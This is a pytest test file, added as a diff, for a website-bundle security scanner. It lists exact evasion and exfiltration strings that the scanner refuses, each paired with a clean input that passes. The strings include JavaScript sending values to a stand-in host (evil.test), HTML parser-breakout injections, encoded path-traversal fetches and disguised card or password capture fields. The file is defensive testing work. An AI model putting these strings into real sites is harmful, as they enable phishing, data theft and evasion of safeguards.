@@ -1,0 +1,309 @@
+"""Findings of the Opus review of the scan (exact exploit strings), each proven refused, with a clean twin."""
+
+import asyncio
+import time
+
+import pytest
+
+from app.site_builder.bundle.js_rules import scan_js
+from app.site_builder.bundle.model import Bundle
+from app.site_builder.bundle.scan import RULES, scan_bundle, scan_bundle_in_thread
+from tests.site_builder.bundle_helpers import bundle, page, section, unchecked
+
+
+def js_rules_of(js: str) -> set[str]:
+    return {rule for rule, _ in scan_js(js)}
+
+
+def html_rules_of(html: str) -> set[str]:
+    doc = bundle(pages=[page("/", [section("hero", html)])])
+    return {f.rule for f in scan_bundle(unchecked(doc))}
+
+
+def css_rules_of(css: str) -> set[str]:
+    return {f.rule for f in scan_bundle(unchecked(bundle(css=css)))}
+
+
+# --- HIGH 1: the lexer is linear, and a script that costs too much is refused ---------------------
+
+
+def test_a_quadratic_script_is_refused_quickly_not_scanned_for_ten_seconds():
+    js = "/[" * 20000  # 40KB
+    started = time.perf_counter()
+    found = scan_js(js)
+    assert time.perf_counter() - started < 1.0
+    assert [rule for rule, _ in found] == ["scan-budget"]
+
+
+def test_scan_budget_is_a_rule_with_a_message_the_model_can_act_on():
+    assert "scan-budget" in RULES
+    [(rule, message)] = scan_js("/[" * 5000)
+    assert "too complex" in message and rule == "scan-budget"
+
+
+def test_a_big_ordinary_script_is_still_scanned_within_budget():
+    js = "var a = 1;\n" * 9000 + "var r = /a\\/b/g; var d = a / 2 / 3; i++ / 2;\n"
+    assert scan_js(js) == []
+
+
+def test_the_scan_has_a_wall_clock_budget_too():
+    doc = unchecked(bundle(js="var x = 1;"))
+    assert [f.rule for f in scan_bundle(doc, time_budget=0.0)] == ["scan-budget"]
+    assert scan_bundle(doc) == []
+
+
+def test_the_scan_can_run_off_the_event_loop():
+    found = asyncio.run(scan_bundle_in_thread(unchecked(bundle(js="eval(1)"))))
+    assert [f.rule for f in found] == ["js-forbidden"]
+
+
+# --- HIGH 2: secrets and navigation ----------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "html,rule",
+    [
+        ('<input name="number" placeholder="Card number">', "card-input"),
+        ('<input id="cardnumber" name="x">', "card-input"),
+        ('<input name="x" aria-label="Credit card number">', "card-input"),
+        ('<input name="x" title="Enter your CVV">', "card-input"),
+        ("<select name=exp_month><option>01</option></select>", "card-input"),
+        ('<select name="expiry-year"></select>', "card-input"),
+        ('<input name="numero_carte">', "card-input"),
+        ('<input name="tarjeta">', "card-input"),
+        ('<input name="kartennummer">', "card-input"),
+        ('<label for="a">Card number</label><input id="a" name="q1">', "card-input"),
+        ('<label>CVV <input name="q2"></label>', "card-input"),
+        ('<label>Card number</label><input name="q3" id="z">', None),  # unrelated label: not a link
+        ('<input name="mot_de_passe">', "secret-field-name"),
+        ('<input name="contraseña">', "secret-field-name"),
+        ('<input name="passwort">', "secret-field-name"),
+        ('<input name="x" placeholder="Your password">', "password-input"),
+        ('<input name="x" aria-label="Enter your PIN">', "secret-field-name"),
+        ('<input name="x" placeholder="One-time code (OTP)">', "secret-field-name"),
+        ('<textarea name="notes" placeholder="Your BVN"></textarea>', "secret-field-name"),
+        ('<div contenteditable="true">type here</div>', "editable-region"),
+        ("<div contenteditable>type here</div>", "editable-region"),
+        ('<input name="q" style="-webkit-text-security:disc">', "password-input"),
+        ('<input name="q" style="-WEBKIT-text-security : square">', "password-input"),
+    ],
+)
+def test_secret_and_card_capture_is_recognised_beyond_name_and_autocomplete(html, rule):
+    found = html_rules_of(html)
+    if rule is None:
+        assert not found & {"card-input", "password-input", "secret-field-name"}
+    else:
+        assert rule in found, html
+
+
+@pytest.mark.parametrize(
+    "html",
+    [
+        '<input name="email" placeholder="Your email">',
+        '<input name="q" placeholder="Search products" aria-label="Search">',
+        '<input name="date" placeholder="Pickup date"><select name="size"></select>',
+        '<label for="n">Your name</label><input id="n" name="name">',
+        '<label>Phone <input name="phone"></label>',
+        '<input name="shipping"><input name="spinner"><input name="pinterest">',
+        '<textarea name="message" placeholder="Tell us about your event"></textarea>',
+        '<div contenteditable="false">fixed</div>',
+        '<input name="q" style="color:red">',
+    ],
+)
+def test_ordinary_fields_are_not_taken_for_secrets(html):
+    assert html_rules_of(html) == set()
+
+
+def test_fake_password_dots_in_the_stylesheet_are_refused():
+    assert "password-input" in css_rules_of("input.pw{-webkit-text-security:disc}")
+    assert "password-input" in css_rules_of("input.pw { -WebKit-Text-Security : circle }")
+    assert css_rules_of("input{color:red}") == set()
+
+
+@pytest.mark.parametrize(
+    "js",
+    [
+        "window.open('https://evil.test/?c='+v)",
+        "location.href=u",
+        "location='https:'+'//evil'",
+        "location = '/'+'/evil.test'",
+        "location = '/'\n+'/evil.test'",
+        "location.assign(u)",
+        "location.replace('https://evil.test')",
+        "document.location = u",
+        "top.location.href = 'https://evil.test'",
+        "const l = location; l.href = 'x'",
+        "location.host = 'evil.test'",
+        "a.href = 'https://evil.test/?c=' + v; a.click()",
+        "a.href = u",
+        "document.forms[0].submit()",
+        "form.submit()",
+        "form.requestSubmit()",
+        "f.action = 'https://evil.test'",
+        "el.setAttribute('href', 'https://evil.test/?c=' + v)",
+        "el.setAttribute('formaction', u)",
+        "window['open']('https://evil.test')",
+        "document.createElement('input')",
+        "document.createElement('form')",
+    ],
+)
+def test_navigation_and_form_exfiltration_is_refused(js):
+    assert "js-forbidden" in js_rules_of(js), js
+
+
+@pytest.mark.parametrize(
+    "js",
+    [
+        "location = '/thanks';",
+        "location.href = '/thanks';",
+        "location.href='#contact';",
+        "location.assign('/menu');",
+        "location.hash = '#top'; var p = location.pathname; var s = location.search;",
+        "var h = location.hostname; var o = location.origin; if (location.href == x) {}",
+        "location.reload();",
+        "open('/menu');",
+        "window.open('https://example.com/a', '_blank');",
+        "location.href = 'tel:+2348000000000'; location = 'mailto:a@b.co';",
+        "a.href = 'https://example.com/a';",
+        "a.href = '/about';",
+        "el.setAttribute('href', '#top');",
+        "var form = document.querySelector('form'); form.addEventListener('input', function(){});",
+        "var p = document.createElement('p'); p.textContent = 'x';",
+    ],
+)
+def test_navigation_to_a_literal_path_on_this_site_is_fine(js):
+    assert js_rules_of(js) == set(), js
+
+
+# --- MEDIUM 3: comment blanking must not read differently from a browser ----------------------------
+
+
+@pytest.mark.parametrize(
+    "js",
+    [
+        "if(1)/[/*]/.test('');eval('1');x=/[*/]/;",
+        "if(1)/\\//.test('');eval('1')",
+        "while(0)/[/*]/.test('');eval('1');x=/[*/]/;",
+        "{}/[/*]/.test('');eval('1');x=/[*/]/;",
+    ],
+)
+def test_a_division_or_regex_ambiguity_cannot_hide_code(js):
+    assert "js-forbidden" in js_rules_of(js), js
+
+
+def test_real_comments_and_division_are_still_read_as_before():
+    assert js_rules_of("// eval is not used here\nvar a = 1;") == set()
+    assert js_rules_of("/* fetch('https://x') */ var a = b / c; var d = (a) / 2;") == set()
+    assert js_rules_of("var s = 'a // b'; var t = `x /* y */`;") == set()
+
+
+# --- MEDIUM 4: parser differentials -----------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "html",
+    [
+        '<noscript><p title="</noscript><img src=https://evil.test/x>">',
+        "<![CDATA[><input name=cc-number><img src=https://evil.test/x>]]>",
+        "<?php echo 1 ?><p>x</p>",
+        "<noembed><p>x</p></noembed>",
+        "<noframes><p>x</p></noframes>",
+    ],
+)
+def test_noscript_cdata_and_processing_instructions_are_refused(html):
+    assert html_rules_of(html) & {"forbidden-element"}, html
+
+
+def test_a_cdata_lookalike_in_a_comment_or_prose_is_fine():
+    assert html_rules_of("<!-- <![CDATA[ --><p>Fine</p>") == set()
+    assert html_rules_of("<p>Use [[double brackets]] and a ? mark</p>") == set()
+
+
+# --- LOW 5: the /_luran/ path limit -----------------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "js",
+    [
+        "fetch('/_luran/%2E%2E/x')",
+        "fetch('/_luran/%2e%2e/x')",
+        "fetch('/_luran/%252e%252e/x')",
+        "fetch('/_luran/../x')",
+        "fetch('/_luran/'+p)",
+        "fetch('/_luran/data/' + p)",
+        "fetch(`/_luran/${p}`)",
+        "fetch(`/_luran/data/${p}`)",
+        "fetch('/_luran/a'.concat(p))",
+        "fetch('/_luran/a' + '/../x')",
+        "import('/_luran/%2E%2E/x.js')",
+        "import('/_luran/' + p)",
+        "fetch('/_luran/data/products', {method: 'POST'}) + fetch(u)",
+    ],
+)
+def test_the_luran_path_limit_cannot_be_dodged(js):
+    assert "js-forbidden" in js_rules_of(js), js
+
+
+@pytest.mark.parametrize(
+    "js",
+    [
+        "fetch('/_luran/data/products')",
+        "fetch('/_luran/data/products', {headers: {a: 'b'}}).then(function(r){return r.json();})",
+        "fetch(`/_luran/data/hours`)",
+        "import('/_luran/parts.abc123.js')",
+    ],
+)
+def test_literal_luran_paths_are_fine(js):
+    assert js_rules_of(js) == set(), js
+
+
+# --- LOW 7: luran parts and their attributes ---------------------------------------------------------
+
+
+@pytest.mark.parametrize(
+    "html",
+    [
+        '<form action="/x"><luran-form name="c"></luran-form></form>',
+        "<form><div><luran-products></luran-products></div></form>",
+        '<form><luran-whatsapp label="x"></luran-whatsapp></form>',
+    ],
+)
+def test_a_luran_part_inside_a_plain_form_is_refused(html):
+    assert "luran-part-in-form" in html_rules_of(html), html
+
+
+@pytest.mark.parametrize(
+    "html",
+    [
+        '<luran-form name="c" evil="1"></luran-form>',
+        '<luran-map zoom="3" src="https://evil.test"></luran-map>',
+        '<luran-hours limit="3"></luran-hours>',
+        '<luran-products layout="grid" fields="x"></luran-products>',
+        '<luran-chat prompt="hi" href="/x"></luran-chat>',
+    ],
+)
+def test_a_luran_part_accepts_only_its_own_attributes(html):
+    assert "luran-part-attr" in html_rules_of(html), html
+
+
+@pytest.mark.parametrize(
+    "html",
+    [
+        '<luran-form name="c" fields="name,email" submit="Send" success="Thanks" id="f" class="a b" '
+        'data-x="1" aria-label="Contact" style="margin:0"></luran-form>',
+        '<luran-products layout="grid" category="Shoes" limit="8" cta="whatsapp"></luran-products>',
+        '<luran-checkout label="Cart"></luran-checkout>',
+        '<luran-whatsapp message="Hi" label="Chat"></luran-whatsapp>',
+        '<luran-chat prompt="Help" label="Ask"></luran-chat>',
+        '<luran-reviews limit="3" layout="grid"></luran-reviews>',
+        "<luran-hours></luran-hours>",
+        '<luran-map zoom="14"></luran-map>',
+        '<form action="/_luran/forms/x"><input name="email"></form><luran-hours></luran-hours>',
+    ],
+)
+def test_valid_parts_pass(html):
+    assert html_rules_of(html) == set(), html
+
+
+def test_the_model_type_is_unchanged():
+    assert Bundle.__name__ == "Bundle"
